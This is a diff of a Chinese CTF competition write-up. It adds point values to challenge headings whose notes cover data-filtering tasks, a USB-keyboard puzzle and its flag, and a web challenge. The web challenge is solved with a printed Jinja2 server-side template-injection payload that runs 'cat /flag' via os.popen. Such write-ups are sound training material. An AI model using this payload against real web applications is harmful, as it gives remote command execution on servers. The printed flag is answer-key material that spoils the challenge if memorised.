@@ -1,4 +1,4 @@
-# DS6-1 ShieldCall
+# DS6-1 ShieldCall 100分
 关键 Python 代码逻辑如下
 ```python
     def _mask(kind, value):
@@ -16,7 +16,7 @@
 
 <img width="865" height="546" alt="image" src="https://github.com/user-attachments/assets/6aaf4702-a21d-41b1-8410-28eecd5c0990" />
 
-# DS6-2 LibRelay
+# DS6-2 LibRelay 200分
 使用 phpStudy 运行 WNMP，将 .sql 文件导入使用 phpmyadmin 进行查询导出为 .csv 文件进行拼接，第一个条件使用 Python+pandas 筛选
 ## TICKET_MISSING  票据编号在馆际票据接入归档中不存在
 赛后记：一开始没想好这个怎么写先写后面的了，后来还读了半天本地的 PostgreSQL 的文档尝试找到能解决问题的 SQL 语句写法，最后这个实在不知道怎么用 SQL 写了，尝试在 Excel 里寻找公式解决问题好像也没有能用的，最后没招了写出来个 $O(n^2)$ 的狗屎 Python 脚本，But it works，csv 文件是用本地 phpStudy 里的 phpMyAdmin 导入 .sql 文件之后两个表分别导出的
@@ -67,7 +67,7 @@ WHERE (`gateway_egress_log`.`field_code` = 'AR-MANUSCRIPT' OR gateway_egress_log
  
 <img width="865" height="546" alt="image" src="https://github.com/user-attachments/assets/2f43f5fb-b2e7-48b6-b8a1-c12ad7983080" />
 
-# Misc 5-1 键盘侠的 USB 日记
+# Misc 5-1 键盘侠的 USB 日记 50分
 将a替换为0，b替换为1，删除所有换行符，使用PuzzleSolver转为二维码，使用PixPin截图识别二维码获得flag
   
 `DASCTF{9a37252d-3e8e-4e79-a492-4b488b5c18ad}`
@@ -76,7 +76,7 @@ WHERE (`gateway_egress_log`.`field_code` = 'AR-MANUSCRIPT' OR gateway_egress_log
 
 <img width="318" height="318" alt="image" src="https://github.com/user-attachments/assets/36d68bb9-0260-4218-b62c-560e30d36b13" />
 
-# Web 1-1 pynote
+# Web 1-1 pynote 100分
 使用个人离线知识库中的模板注入获得flag
  
 `{{ config.__class__.__init__.__globals__['os'].popen('cat /flag').read() }}`
